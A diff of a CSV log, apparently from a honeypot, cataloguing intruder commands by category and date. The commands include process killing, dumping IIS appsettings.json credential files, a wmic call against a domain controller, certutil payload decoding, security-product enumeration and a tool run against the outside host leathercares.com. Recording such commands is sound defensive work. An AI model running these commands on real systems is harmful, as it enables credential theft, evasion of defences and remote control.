+taskkill /F /PID 7572 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7968 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8076 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8284 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8388 /PID 6700 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8452 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 9032 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9260 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 9348 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 9352 /PID 12500 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -10955,7 +10986,7 @@ taskkill /f /im w62eb2.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w68def.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w6df6c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w73744.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
-taskkill /f /im w7c7ae.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w77de0.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7cd1f.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7d585.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8849a.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -10981,6 +11012,7 @@ taskkill /f /im wc377c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wce3ee.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wcf1c3.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wd2856.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im wd406b.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd5289.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd613e.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im we772e.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
@@ -10988,6 +11020,7 @@ taskkill /f /im we7f3f.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wf4f88.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im wf6e26.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im wfae52.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+"tasklist /fi ""imagename eq w3wp.exe""",discovery,1,1,2026-12-28,2026-12-28,canned
 "tasklist /fo csv /nh | findstr /i ""powershell cmd""",discovery,1,1,2026-12-27,2026-12-27,canned
 "tasklist /fo csv /nh | findstr /i ""powershell w3wp cmd wp3""",discovery,1,1,2026-12-27,2026-12-27,canned
 tasklist /fo csv | findstr /i mcb,discovery,1,1,2026-12-24,2026-12-24,canned
@@ -11122,6 +11155,7 @@ type C:\inetpub\wwwroot\appsettings.Production.json > C:\Windows\Temp\o_ec8wzq.t
 type C:\inetpub\wwwroot\appsettings.json > C:\Windows\Temp\o_wei9d4.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 type C:\inetpub\wwwroot\g.b64,other,1,1,2026-12-28,2026-12-28,canned
 type C:\inetpub\wwwroot\getfile2.aspx,other,1,1,2026-12-27,2026-12-27,canned
+type C:\inetpub\wwwroot\m4.txt,other,1,1,2026-12-28,2026-12-28,canned
 type C:\inetpub\wwwroot\ping.txt,other,1,1,2026-12-27,2026-12-27,canned
 type C:\inetpub\wwwroot\s1.txt,other,1,1,2026-12-28,2026-12-28,canned
 type C:\inetpub\wwwroot\s4.txt,other,1,1,2026-12-28,2026-12-28,canned
@@ -11218,4 +11252,5 @@ wmic /node:DEN-DC-01 /user:<honeypot>\svcsqlagent /password:<canary> computersys
 "wmic process call create ""certutil -decode C:\Windows\Temp\np.exe.cab.b64 C:\Windows\Temp\np.exe.cab"" > C:\Windows\Temp\n05b00f2b.txt 2>&1",download,1,1,2026-12-25,2026-12-25,canned
 "wmic process call create ""cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe leathercares.com 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORozmj1m61SYo > C:\Windows\Temp\p.txt 2>&1""",execution,1,1,2026-12-24,2026-12-24,llm
 "wmic process call create ""cmd /c echo WT13 > C:\Windows\Temp\wt.txt""",execution,1,1,2026-12-24,2026-12-24,llm
+"wmic process where ""name='w3wp.exe'"" get ProcessId,CreationDate",discovery,1,1,2026-12-28,2026-12-28,canned
 "wmic service where ""state='running' and (name like '%Hips%' or name like '%Aegis%' or name like '%Aliyun%' or name like '%360%' or name like '%QQPCMgr%' or name like '%Huorong%')"" get name > C:\Windows\Temp\nf33b06a2.txt 2>&1",discovery,1,1,2026-12-25,2026-12-25,canned
